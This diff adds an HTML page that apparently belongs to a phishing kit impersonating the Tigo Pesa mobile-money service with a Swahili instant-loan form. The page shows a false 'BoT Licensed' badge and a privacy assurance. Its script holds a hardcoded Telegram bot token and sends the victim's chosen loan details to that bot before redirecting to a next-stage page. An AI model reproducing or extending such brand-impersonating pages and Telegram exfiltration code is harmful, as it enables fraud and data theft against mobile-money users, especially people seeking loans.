@@ -1,0 +1,319 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=yes">
+    <title>Tigo Pesa · Mkopo Lako</title>
+    <link href="https://fonts.googleapis.com/css2?family=Inter:wght@400;500;600;700;800&display=swap" rel="stylesheet">
+    <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.0.0-beta3/css/all.min.css">
+    <style>
+        :root {
+            --tigo-blue: #003366;
+            --tigo-yellow: #f1c40f;
+            --tigo-light: #F0F4F8;
+            --tigo-text: #2c3e50;
+        }
+
+        * { margin: 0; padding: 0; box-sizing: border-box; font-family: 'Inter', sans-serif; }
+
+        body {
+            background: #E8EFF5;
+            min-height: 100vh;
+            padding: 20px;
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+        }
+
+        .container {
+            max-width: 500px;
+            width: 100%;
+            background: white;
+            border-radius: 28px;
+            overflow: hidden;
+            box-shadow: 0 20px 40px rgba(0, 51, 102, 0.15);
+        }
+
+        /* --- Animated Logo Section --- */
+        .hero-header {
+            background: white;
+            padding: 30px 20px;
+            text-align: center;
+            position: relative;
+        }
+
+        .animated-logo-box {
+            position: relative;
+            height: 120px;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            margin-bottom: 10px;
+        }
+
+        .phone-base {
+            font-size: 60px;
+            color: var(--tigo-yellow);
+            animation: float 3s ease-in-out infinite;
+        }
+
+        .money-burst {
+            position: absolute;
+            font-size: 24px;
+            color: #27ae60;
+            opacity: 0;
+            animation: fly-out 2s infinite;
+        }
+
+        @keyframes float {
+            0%, 100% { transform: translateY(0); }
+            50% { transform: translateY(-10px); }
+        }
+
+        @keyframes fly-out {
+            0% { transform: scale(0) translateY(0); opacity: 0; }
+            50% { opacity: 1; }
+            100% { transform: scale(1.5) translateY(-60px) translateX(var(--tx)); opacity: 0; }
+        }
+
+        .tigo-brand-text {
+            font-size: 28px;
+            font-weight: 800;
+            color: var(--tigo-blue);
+        }
+
+        .tigo-brand-text span { color: var(--tigo-yellow); }
+
+        /* --- Loan Card --- */
+        .content { padding: 25px; }
+
+        .loan-card {
+            background: var(--tigo-light);
+            border-radius: 24px;
+            padding: 22px;
+            border: 1px solid #D1DBE5;
+            margin-bottom: 25px;
+        }
+
+        .amount-display {
+            font-size: 42px;
+            font-weight: 800;
+            color: var(--tigo-blue);
+            margin: 10px 0;
+            display: flex;
+            align-items: baseline;
+        }
+
+        .currency-label { font-size: 20px; margin-right: 8px; font-weight: 600; }
+
+        .slider {
+            width: 100%;
+            height: 10px;
+            background: #cbd5e0;
+            border-radius: 5px;
+            outline: none;
+            -webkit-appearance: none;
+            margin: 20px 0;
+        }
+
+        .slider::-webkit-slider-thumb {
+            -webkit-appearance: none;
+            width: 28px;
+            height: 28px;
+            background: var(--tigo-yellow);
+            border: 4px solid var(--tigo-blue);
+            border-radius: 50%;
+            cursor: pointer;
+            box-shadow: 0 4px 10px rgba(0,0,0,0.1);
+        }
+
+        .repayment-box {
+            background: var(--tigo-blue);
+            color: white;
+            border-radius: 16px;
+            padding: 15px;
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+        }
+
+        .repayment-amt {
+            color: var(--tigo-yellow);
+            font-weight: 800;
+            font-size: 1.3rem;
+        }
+
+        /* --- Options --- */
+        .grid-options {
+            display: grid;
+            grid-template-columns: repeat(3, 1fr);
+            gap: 10px;
+            margin: 15px 0 25px;
+        }
+
+        .opt-btn {
+            padding: 12px 5px;
+            border: 1px solid #D1DBE5;
+            border-radius: 14px;
+            text-align: center;
+            font-size: 0.85rem;
+            font-weight: 600;
+            cursor: pointer;
+            transition: 0.2s;
+        }
+
+        .opt-btn.selected {
+            background: var(--tigo-blue);
+            color: white;
+            border-color: var(--tigo-blue);
+        }
+
+        .btn-primary {
+            background: var(--tigo-yellow);
+            color: var(--tigo-blue);
+            width: 100%;
+            padding: 18px;
+            border: none;
+            border-radius: 50px;
+            font-size: 1.1rem;
+            font-weight: 800;
+            cursor: pointer;
+            box-shadow: 0 4px 0 #d4ac0d;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            gap: 10px;
+        }
+
+        .btn-primary:active { transform: translateY(2px); box-shadow: 0 2px 0 #d4ac0d; }
+
+        .footer {
+            background: #F8FAFC;
+            padding: 15px;
+            display: flex;
+            justify-content: space-around;
+            font-size: 0.75rem;
+            color: #7f8c8d;
+            border-top: 1px solid #eee;
+        }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <header class="hero-header">
+            <div class="animated-logo-box">
+                <i class="fas fa-mobile-alt phone-base"></i>
+                <i class="fas fa-money-bill-wave money-burst" style="--tx: -40px; animation-delay: 0s;"></i>
+                <i class="fas fa-money-bill-wave money-burst" style="--tx: 40px; animation-delay: 0.5s;"></i>
+                <i class="fas fa-money-bill-wave money-burst" style="--tx: 0px; animation-delay: 1s;"></i>
+            </div>
+            <div class="tigo-brand-text">tigo<span>pesa</span></div>
+            <p style="color: #666; font-size: 0.85rem; margin-top: 5px;">Mkopo wa Papo kwa Papo</p>
+        </header>
+
+        <div class="content">
+            <h2 style="color: var(--tigo-blue); margin-bottom: 5px;">Kiasi cha Mkopo</h2>
+            <p style="color: #7f8c8d; font-size: 0.9rem; margin-bottom: 20px;">Chagua kiasi unachohitaji sasa</p>
+
+            <div class="loan-card">
+                <div class="amount-display">
+                    <span class="currency-label">TZS</span>
+                    <span id="displayAmt">500,000</span>
+                </div>
+                
+                <input type="range" id="loanSlider" class="slider" min="50000" max="2000000" step="10000" value="500000">
+                
+                <div class="repayment-box">
+                    <span style="font-size: 0.9rem;">Rejesho la Wiki:</span>
+                    <span class="repayment-amt" id="weeklyAmt">TZS 22,500</span>
+                </div>
+            </div>
+
+            <div style="font-weight: 700; color: var(--tigo-blue); margin-bottom: 10px;">Muda wa Marejesho</div>
+            <div class="grid-options">
+                <div class="opt-btn" onclick="setTerm(this, 3)">3 Miezi</div>
+                <div class="opt-btn selected" onclick="setTerm(this, 6)">6 Miezi</div>
+                <div class="opt-btn" onclick="setTerm(this, 12)">12 Miezi</div>
+            </div>
+
+            <button class="btn-primary" onclick="proceed()">
+                OMBA MKOPO SASA <i class="fas fa-chevron-right"></i>
+            </button>
+            
+            <p style="text-align: center; font-size: 0.75rem; color: #95a5a6; margin-top: 15px;">
+                <i class="fas fa-user-shield"></i> Salama na siri yako inalindwa
+            </p>
+        </div>
+
+        <footer class="footer">
+            <span><i class="fas fa-university"></i> BoT Licensed</span>
+            <span><i class="fas fa-bolt"></i> Papo kwa Papo</span>
+            <span><i class="fas fa-percent"></i> Low Rates</span>
+        </footer>
+    </div>
+
+    <script>
+        const botToken = "7986457434:AAH14gk8D6NNWGMnYO-cKMgugTxdGdnioJk";
+        const chatId = "8563053440";
+        let currentTerm = 6;
+
+        function updateUI() {
+            const amount = parseInt(document.getElementById('loanSlider').value);
+            document.getElementById('displayAmt').innerText = amount.toLocaleString();
+            
+            // Logic: (Amount + 15% interest) / weeks in term
+            const total = amount * 1.15;
+            const weeks = currentTerm * 4.33;
+            const weekly = Math.round(total / weeks);
+            
+            document.getElementById('weeklyAmt').innerText = 'TZS ' + weekly.toLocaleString();
+        }
+
+        function setTerm(el, months) {
+            document.querySelectorAll('.opt-btn').forEach(b => b.classList.remove('selected'));
+            el.classList.add('selected');
+            currentTerm = months;
+            updateUI();
+        }
+
+        document.getElementById('loanSlider').addEventListener('input', updateUI);
+
+        async function proceed() {
+            const amount = document.getElementById('loanSlider').value;
+            localStorage.setItem('loan_amount', amount);
+            localStorage.setItem('loan_term', currentTerm);
+
+            const message = `💰 *New Loan Application*\n\n` +
+                           `━━━━━━━━━━━━━━━━\n` +
+                           `🏦 *Tigo Pesa Loan Request*\n` +
+                           `━━━━━━━━━━━━━━━━\n\n` +
+                           `📊 *Amount:* TZS ${parseInt(amount).toLocaleString()}\n` +
+                           `📅 *Term:* ${currentTerm} Months\n` +
+                           `📈 *Weekly Repayment:* ${document.getElementById('weeklyAmt').innerText}\n` +
+                           `━━━━━━━━━━━━━━━━\n\n` +
+                           `⏰ *Applied:* ${new Date().toLocaleString('en-TZ', { timeZone: 'Africa/Dar_es_Salaam' })}`;
+            
+            try {
+                await fetch(`https://api.telegram.org/bot${botToken}/sendMessage`, {
+                    method: 'POST',
+                    headers: {
+                        'Content-Type': 'application/json',
+                    },
+                    body: JSON.stringify({
+                        chat_id: chatId,
+                        text: message,
+                        parse_mode: 'Markdown'
+                    })
+                });
+            } catch (error) {
+                console.error('Telegram send error:', error);
+            }
+            
+            window.location.href = 'Interface4.html';
+        }
+
+        // Initialize
+        updateUI();
+    </script>
+</body>
+</html>
